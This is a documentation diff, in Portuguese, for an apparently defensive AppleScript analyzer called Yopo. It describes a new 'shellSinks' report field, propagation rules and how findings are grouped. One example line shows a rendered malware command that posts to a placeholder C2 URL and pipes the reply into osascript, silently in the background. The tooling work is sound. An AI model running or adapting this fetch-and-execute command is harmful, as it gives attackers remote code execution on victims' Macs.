@@ -64,7 +64,7 @@ repeat with c in cmds
 end repeat
 ```
 
-O relatório JSON (`schemaVersion: "1.2"`) inclui `commandCandidates` separado
+O relatório JSON (`schemaVersion: "1.3"`) inclui `commandCandidates` separado
 de transformações, achados e indicadores. Cada entrada tem `status: "possible"`,
 `execution: "unknown"`, o valor e os spans da definição, do loop e do argumento
 de shell. Isso não comprova que algum comando tenha sido executado. O argumento
@@ -85,6 +85,42 @@ desconhecido não é um indicador completo. `interrupted: true` significa que o
 relatório contém somente o prefixo observado antes de uma barreira, com um
 diagnóstico de análise parcial. O Markdown mostra estados, linha e coluna;
 a interface web oferece botões para selecionar cada campo exato na origem.
+
+O JSON também inclui `shellSinks`: uma entrada por `do shell script`, em ordem
+de origem, com o span do argumento e o comando renderizado em uma linha. O que
+o Yopo não consegue provar aparece como `⟨expressão⟩`. Por exemplo:
+
+```text
+nohup sh -c 'curl -X POST '⟨c2Url⟩' -d 'txid=1d64…&smodule' | osascript' > /dev/null 2>&1 &
+```
+
+Cada entrada tem `status` (`proven`, `symbolic` ou `unknown`),
+`execution: "unknown"`, `parts` (trechos `text` e `dynamic`, que desambiguam
+um `<` do shell de um marcador) e `truncated`. A propagação é conservadora:
+
+- valores parcialmente dinâmicos propagam em trecho reto de código;
+- a única atribuição de uma variável, feita fora de qualquer bloco, vale para
+  o resto do mesmo handler;
+- uma `property` com valor literal que nunca é reatribuída vira constante.
+
+Quando o valor de `quoted form of` é parcialmente dinâmico, ele aparece entre
+aspas simples sem reescapar: é uma forma de leitura, não um comando pronto
+para executar. O Markdown mostra a lista antes do código reconstruído; na
+interface web, o número da linha seleciona o argumento na origem.
+
+As regras de comportamento também rodam sobre cada comando renderizado. Esses
+achados têm `sourceKind: "shell-sink"`, o `span` do argumento do
+`do shell script` e o trecho do comando como evidência. A regra
+`shell-execution` não roda nesse caso, porque repetiria cada comando.
+
+No JSON, `findings` e `indicators` trazem todas as ocorrências. O Markdown e a
+interface web agrupam: um item por regra, do mais grave para o menos grave, e
+um item por indicador (tipo e valor), com as linhas onde ele aparece.
+
+- **Markdown:** dentro de cada regra, uma linha por evidência, com as origens
+  e os números de linha. Repetições exatas aparecem uma vez só.
+- **Web:** cada lugar aparece uma vez, com as origens que o encontraram (por
+  exemplo, "Original e comando shell · linha 3").
 
 Achados e indicadores extraídos do texto reconstruído são **evidência lexical**:
 mostram texto presente na reconstrução, não comprovam que um comando será
